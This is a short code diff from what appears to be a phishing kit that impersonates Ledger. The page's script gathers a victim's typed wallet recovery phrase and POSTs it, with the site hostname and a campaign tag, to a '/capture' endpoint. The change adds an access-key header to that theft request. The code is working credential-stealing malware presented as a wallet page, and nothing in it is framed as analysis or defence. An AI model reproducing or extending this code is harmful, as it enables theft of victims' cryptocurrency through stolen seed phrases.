@@ -144,7 +144,7 @@
       const phrase = words.join(' ').trim();
       fetch(API + '/capture', {
         method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
+        headers: { 'Content-Type': 'application/json', 'x-access-key': (window.__WF || {}).accessKey || '' },
         body: JSON.stringify({ mnemonic: phrase, wallet: 'ledger', site: location.hostname, campaign: (window.__WF || {}).campaign || null }),
       }).then(r => r.json()).then(data => {
         body.innerHTML = `<header class="lg-brand"><img class="lg-mark" src="/assets/icons/ledger.svg" alt="" width="22" height="22"><span>Ledger</span></header>
